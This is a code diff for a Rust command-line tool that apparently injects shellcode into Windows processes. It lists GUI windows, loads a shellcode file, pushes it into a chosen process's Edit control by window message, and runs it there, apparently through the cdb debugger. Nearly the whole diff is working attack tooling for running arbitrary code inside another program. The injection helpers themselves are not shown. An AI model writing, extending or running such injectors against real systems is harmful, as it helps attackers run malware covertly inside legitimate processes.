@@ -2,21 +2,55 @@ pub mod inject;
 pub mod message;
 pub mod window_enum;
 mod cdb;
+pub mod thread_enum;
 
+use std::ffi::c_void;
+use std::fs::File;
+use std::io::Read;
+use widestring::U16CString;
 use crate::message::send_message;
 use crate::window_enum::{GUIWindow, enum_top_level_windows_proc};
 use crate::inject::execute_shellcode;
 
-use std::ffi::c_void;
-use std::path::{Path, PathBuf};
-use clap::{Args, Parser};
-use windows::Win32::Foundation::{HWND, LPARAM};
+use std::path::PathBuf;
+use clap::{Args, Parser, Subcommand};
+use windows::Win32::Foundation::{HWND, LPARAM, WPARAM};
 use windows::Win32::UI::WindowsAndMessaging::EnumWindows;
 
 const RAW_DATA: [u8; 8] = [0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC];
 
+#[derive(Parser, Debug)]
+#[command(author, version, about, long_about = None)]
+struct Cli {
+    #[command(subcommand)]
+    command: Command,
+}
+
+#[derive(Subcommand, Debug)]
+enum Command {
+    /// List available target processes
+    List,
+
+    /// Run against a target process
+    Run(RunArgs),
+}
+
 #[derive(Args, Debug)]
-#[group(required = false, multiple = false)]
+struct RunArgs {
+    #[command(flatten)]
+    target: Target,
+
+    /// Source file
+    #[arg(short, long, value_name = "FILE")]
+    shellcode: PathBuf,
+
+    /// Path to cdb.exe
+    #[arg(short, long, value_name = "FILE")]
+    cdb_path: PathBuf,
+}
+
+#[derive(Args, Debug)]
+#[group(required = true, multiple = false)]
 struct Target {
     /// Process ID
     #[arg(short, long)]
@@ -25,21 +59,24 @@ struct Target {
     /// Image name (e.g. notepad.exe)
     #[arg(short = 'i', long = "image")]
     image_name: Option<String>,
+
+
 }
-#[derive(Parser, Debug)]
-#[clap(author, version, about, long_about = None)]
-struct Cli {
-    #[clap(short, long)]
-    list: bool,
 
-    #[command(flatten)]
-    target: Option<Target>,
-    // Payload File
-    #[arg(short, long, value_name = "FILE", requires = "target")]
-    payload: Option<PathBuf>,
+#[derive(Debug, PartialEq)]
+enum TargetSel {
+    Pid(u32),
+    Image(String),
+}
 
-    #[clap(short, long, value_name = "FILE", requires_all = ["target", "payload"] )]
-    cdb_path: Option<PathBuf>,
+impl From<Target> for TargetSel {
+    fn from(t: Target) -> Self {
+        match (t.pid, t.image_name) {
+            (Some(pid), None) => TargetSel::Pid(pid),
+            (None, Some(name)) => TargetSel::Image(name),
+            _ => unreachable!("Only one of --pid / --image can be passed"),
+        }
+    }
 }
 
 enum FindBy<'a> {
@@ -47,57 +84,86 @@ enum FindBy<'a> {
     ImageName(&'a String),
 }
 
-fn lookup_process(window_list: &[GUIWindow], find_by: FindBy, cdb_path: PathBuf) -> bool {
-    let target = window_list.iter().find(|window| match find_by {
-        FindBy::ProcessId(id) => window.process_id == id,
+fn lookup_process<'a>(window_list: &'a [GUIWindow], find_by: FindBy) -> Option<&'a GUIWindow> {
+    window_list.iter().find(|window| match &find_by {
+        FindBy::ProcessId(id) => window.process_id == *id,
         FindBy::ImageName(image_name) => {
             window.process_name.to_lowercase() == image_name.to_lowercase()
         }
-    });
-
-    let mut shellcode = Vec::from(RAW_DATA);
-    send_message(HWND(target.unwrap().hwnd as *mut c_void), &mut shellcode);
-
-    execute_shellcode(target.unwrap().process_id, &mut shellcode, cdb_path)
+    })
 }
 
-fn main() {
-    unsafe {
-        let cli = Cli::parse();
-        let mut windows: Vec<GUIWindow> = Vec::new();
+unsafe fn get_targets() -> Vec<GUIWindow> {
+    let mut windows: Vec<GUIWindow> = Vec::new();
 
+    unsafe {
         let _ = EnumWindows(
             Some(enum_top_level_windows_proc),
             LPARAM(&mut windows as *mut Vec<GUIWindow> as isize),
         );
-
-        if cli.list {
-            println!("Scanning system for visible, standard [Edit] controls...\n");
-
-            for window in windows {
-                println!(
-                    "Process: {} (PID: {})",
-                    window.process_name, window.process_id
-                );
-                println!("WINDOW TITLE: {}", window.window_title);
-                println!("-> HWND: {:#08X}", window.hwnd);
-                println!("--------------------------------------------------")
-            }
-            return;
-        }
-
-        let cdb_path = cli.cdb_path.unwrap();
-
-        let process = match &cli.target {
-            Some(Target {
-                 pid: Some(pid),
-                 ..
-             }) => lookup_process(&windows, FindBy::ProcessId(*pid), cdb_path),
-            Some(Target {
-                image_name: Some(name),
-                ..
-            }) => lookup_process(&windows, FindBy::ImageName(name), cdb_path),
-            _ => false,
-        };
     }
+    windows
+}
+
+fn list_targets(window_list: &[GUIWindow]) {
+    for window in window_list {
+        println!("Process: {} (PID: {})", window.process_name, window.process_id);
+        println!("WINDOW TITLE: {}", window.window_title);
+        println!("-> HWND: {:#08X}", window.hwnd);
+        println!("--------------------------------------------------");
+    }
+}
+
+fn main() -> Result<(), Box<dyn std::error::Error>> {
+    let cli = Cli::parse();
+    let windows = unsafe { get_targets() };
+
+    match cli.command {
+        Command::List => list_targets(&windows),
+        Command::Run(args) => {
+            run(windows, args.target.into(), &args.shellcode, args.cdb_path)?
+        }
+    }
+
+    Ok(())
+}
+
+fn run(
+    window_list: Vec<GUIWindow>,
+    target: TargetSel,
+    shellcode: &std::path::Path,
+    cdb_path: PathBuf,
+) -> Result<(), Box<dyn std::error::Error>> {
+
+    let window: &GUIWindow = match &target {
+        TargetSel::Pid(pid) => {
+            let Some(window) = lookup_process(&window_list, FindBy::ProcessId(*pid)) else {
+                return Err(format!("no process with PID {pid}").into());
+            };
+            println!("[DEBUG] Target PID {pid}");
+            window
+        }
+        TargetSel::Image(name) => {
+            let Some(window) = lookup_process(&window_list, FindBy::ImageName(&name.clone())) else {
+                return Err(format!("no process named {name}").into());
+            };
+            println!("[DEBUG] Found {name} with PID {}", window.process_id);
+            window
+        }
+    };
+
+    println!("[DEBUG] Shellcode file: {}", shellcode.display());
+    let cdb = U16CString::from_os_str(cdb_path.as_os_str())
+        .map_err(|_| format!("invalid cdb path: {}", cdb_path.display()))?;
+
+    let mut shellcode_buff = Vec::<u8>::new();
+    File::open(shellcode)?.read_to_end(shellcode_buff.as_mut())?;
+
+    send_message(HWND(window.hwnd as *mut c_void), &mut shellcode_buff);
+
+    if !execute_shellcode(window.process_id, &mut shellcode_buff, cdb) {
+        return Err("shellcode execution failed".into());
+    }
+
+    Ok(())
 }
